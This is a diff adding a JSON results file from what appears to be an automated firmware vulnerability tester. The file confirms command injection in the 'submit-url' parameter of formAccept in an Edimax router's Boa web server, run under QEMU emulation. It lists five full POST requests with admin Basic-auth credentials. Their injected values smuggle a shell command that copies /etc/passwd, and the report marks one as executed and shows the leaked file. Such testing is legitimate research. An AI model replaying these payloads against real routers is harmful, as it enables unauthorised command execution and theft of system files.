@@ -1,0 +1,233 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 4,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 1
+  },
+  "verdicts": {
+    "dynamic_confirmed": 1,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 0
+  },
+  "chains": 1,
+  "positive": 1,
+  "control": {
+    "status": "no-crash",
+    "exit": 0,
+    "signal": "",
+    "elapsed": 0.7,
+    "resp": "HTTP/1.0 302 Redirect\r\nDate: Sun, 20 Dec 2026 07:38:15 GMT\r\nServer: Boa/0.94.14rc21\r\nAccept-Ranges: bytes\r\nConnection: close\r\nContent-Type: text/html\r\nLocation: /index1.asp\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://(null)/index1.asp\">location</a>.\r\n\t\tPlease upd",
+    "resp_len": 367,
+    "runtime": "chroot+qemu-mipsel",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 0,
+      "function": "formAccept",
+      "address": "0x47223c",
+      "endpoint": "formAccept",
+      "source": "websGetVar",
+      "source_param": "submit-url",
+      "sink": "system",
+      "sink_category": "ci",
+      "via": "Var",
+      "verdict": "dynamic_confirmed",
+      "rows": [
+        {
+          "req": {
+            "function": "formAccept",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "submit-url",
+            "value": "x'$(cp /etc/passwd /tmp/edimax_full_proof)'",
+            "path": "/goform/formAccept",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "72",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "submit-url=x%27%24%28cp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof%29%27",
+            "channel": "form",
+            "desc": "submit-url 塞 43 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 1.0,
+            "resp": "HTTP/1.0 302 Redirect\r\nDate: Sun, 20 Dec 2026 07:38:16 GMT\r\nServer: Boa/0.94.14rc21\r\nAccept-Ranges: bytes\r\nConnection: close\r\nContent-Type: text/html\r\nLocation: x'$(cp%20/etc/passwd%20/tmp/edimax_full_proof)'\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://(null)/x'$",
+            "resp_len": 436,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formAccept",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "submit-url",
+            "value": "x'`cp /etc/passwd /tmp/edimax_full_proof`'",
+            "path": "/goform/formAccept",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "69",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "submit-url=x%27%60cp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof%60%27",
+            "channel": "form",
+            "desc": "submit-url 塞 42 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 0.8,
+            "resp": "HTTP/1.0 302 Redirect\r\nDate: Sun, 20 Dec 2026 07:38:17 GMT\r\nServer: Boa/0.94.14rc21\r\nAccept-Ranges: bytes\r\nConnection: close\r\nContent-Type: text/html\r\nLocation: x'%60cp%20/etc/passwd%20/tmp/edimax_full_proof%60'\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://(null)/",
+            "resp_len": 438,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formAccept",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "submit-url",
+            "value": "x'\ncp /etc/passwd /tmp/edimax_full_proof\n'",
+            "path": "/goform/formAccept",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "69",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "submit-url=x%27%0Acp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof%0A%27",
+            "channel": "form",
+            "desc": "submit-url 塞 42 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 0.7,
+            "resp": "HTTP/1.0 302 Redirect\r\nDate: Sun, 20 Dec 2026 07:38:17 GMT\r\nServer: Boa/0.94.14rc21\r\nAccept-Ranges: bytes\r\nConnection: close\r\nContent-Type: text/html\r\nLocation: x'%0acp%20/etc/passwd%20/tmp/edimax_full_proof%0a'\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://(null)/",
+            "resp_len": 438,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formAccept",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "submit-url",
+            "value": "x'\ncp /etc/passwd /tmp/edimax_full_proof\n",
+            "path": "/goform/formAccept",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "66",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "submit-url=x%27%0Acp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof%0A",
+            "channel": "form",
+            "desc": "submit-url 塞 41 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 1.0,
+            "resp": "HTTP/1.0 302 Redirect\r\nDate: Sun, 20 Dec 2026 07:38:18 GMT\r\nServer: Boa/0.94.14rc21\r\nAccept-Ranges: bytes\r\nConnection: close\r\nContent-Type: text/html\r\nLocation: x'%0acp%20/etc/passwd%20/tmp/edimax_full_proof%0a\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://(null)/x",
+            "resp_len": 436,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formAccept",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "submit-url",
+            "value": "cp /etc/passwd /tmp/edimax_full_proof",
+            "path": "/goform/formAccept",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "56",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "submit-url=cp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof",
+            "channel": "form",
+            "desc": "submit-url 塞 37 字节 命令注入"
+          },
+          "result": {
+            "status": "exec-confirmed",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 0.9,
+            "resp": "HTTP/1.0 302 Redirect\r\nDate: Sun, 20 Dec 2026 07:38:19 GMT\r\nServer: Boa/0.94.14rc21\r\nAccept-Ranges: bytes\r\nConnection: close\r\nContent-Type: text/html\r\nLocation: cp%20/etc/passwd%20/tmp/edimax_full_proof\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://(null)/cp /etc/p",
+            "resp_len": 424,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": "",
+            "effect": "root:x:0:0:root:/root:/bin/sh\ndnrd:x:1:1:dnrd:/:/bin/sh\nbin:x:1:1:bin:/bin:\ndaemon:x:2:2:daemon:/sbin:\nadm:x:3:4:adm:/var/adm:\nlp:x:4:7:lp:/var/spool/lpd:\nsync:x:5:0:sync:/sbin:/bin/sync\nshutdown:x:6:0:shutdown:/sbin:/sbin/shutdown\nhalt:x:7:0:halt:/sbin:/sbin/halt\nmail:x:8:12:mail:/var/spool/mail:\nn"
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "mipsel",
+    "runtime": "chroot+qemu-mipsel",
+    "binary": "/home/vboxuser/cross-fw/edimax/rootfs/bin/webs",
+    "binary_sha256": "8dccd5230765576d34a3b79fcf2d5955e732892a78b3e016c4f4ca79c3a09958",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "cp /etc/passwd /tmp/edimax_full_proof",
+    "check": "/tmp/edimax_full_proof",
+    "one_shot": false,
+    "retry_on_error": true,
+    "rootfs": "/home/vboxuser/cross-fw/edimax/rootfs",
+    "host": "127.0.0.1",
+    "bootstrap_path": null
+  },
+  "generated_at": 1797752300.6425538,
+  "binary": "/home/vboxuser/cross-fw/edimax/rootfs/bin/webs"
+}
